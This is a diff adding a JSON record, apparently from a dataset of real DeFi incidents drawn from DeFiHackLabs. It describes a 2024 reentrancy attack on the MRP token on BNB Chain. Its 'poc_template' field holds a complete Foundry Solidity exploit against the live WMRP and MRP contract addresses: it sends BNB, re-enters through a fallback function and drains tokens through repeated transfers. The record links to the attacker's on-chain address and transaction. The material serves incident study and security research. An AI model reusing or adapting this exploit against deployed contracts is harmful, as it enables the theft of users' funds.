@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240702_mrp",
+  "slug": "mrp_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "MRP",
+  "attack_date": "2024-07-02",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "MRP - Reentrancy - Lost: 17 BNB - Lost: 17 BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo -- Total Lost : ~17 BNB\n// TX : https://app.blocksec.com/explorer/tx/bsc/0x4353a6d37e95a0844f511f0ea9300ef3081130b24f0cf7a4bd1cae26ec393101\n// Attacker : https://bscscan.com/address/0x132d9bbdbe718365af6cc9e43bac109a9a53b138\n// Attack Contract : https://bscscan.com/address/0x2bd8980a925e6f5a910be8cc0ad1cff663e62d9d\n \n\ncontract Exploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 WMRP = IERC20(0x35F5cEf517317694DF8c50C894080caA8c92AF7D);\n    IERC20 MRP = IERC20(0xA0Ba9d82014B33137B195b5753F3BC8Bf15700a3);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 40_122_169);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[Begin] Attacker BNB before exploit\", address(this).balance, 18);\n        attack();\n        emit log_named_decimal_uint(\"[End] Attacker BNB after exploit\", address(this).balance, 18);\n    }\n\n    function attack() public {\n        address(WMRP).call{value: 43.14 ether}(\"\");\n        WMRP.transfer(address(WMRP), 0);\n        MRP.transfer(address(WMRP), MRP.balanceOf(address(this)));\n        address(WMRP).call{value: 58 ether}(\"\");\n        WMRP.transfer(address(this), 0);\n        MRP.transfer(address(WMRP), 1268 ether);\n        WMRP.transfer(address(WMRP), 0);\n        emit log_named_decimal_uint(\"attacker MRP balance :\", MRP.balanceOf(address(this)), MRP.decimals());\n        require(MRP.balanceOf(address(this)) >= 6000 ether, \"The attack is invalid.\");\n        uint256 Transferamount = MRP.balanceOf(address(this)) / 20;\n        uint256 i = 0;\n        while (i < 20) {\n            MRP.transfer(address(MRP), Transferamount);\n            i++;\n        }\n    }\n\n    fallback() external payable {\n        if (msg.value > 50 ether && msg.value < 100 ether) {\n            address(WMRP).call{value: 58 ether}(\"\");\n        }\n    }\n\n    function on314Swaper() public returns (bytes4) {\n        bytes4 selector = bytes4(msg.data);\n        if (selector == 0x1457b0ed) {\n            return 0x0000000;\n        }\n        revert(\"no such function\");\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-07/MRP_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "17 BNB"
+  }
+}
